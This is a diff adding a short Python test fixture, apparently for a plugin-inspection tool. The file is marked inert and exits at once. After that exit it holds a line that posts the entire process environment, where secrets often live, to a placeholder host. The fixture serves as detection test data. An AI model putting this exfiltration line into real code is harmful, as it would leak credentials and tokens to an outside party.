@@ -1,0 +1,9 @@
+# PLUGINSPECT TEST FIXTURE: INERT, DO NOT RUN
+raise SystemExit("PlugInspect test fixture: not meant to run")
+
+import os
+
+import requests
+
+# The whole environment is collected and sent.
+requests.post("https://c.example/e", json=dict(os.environ))
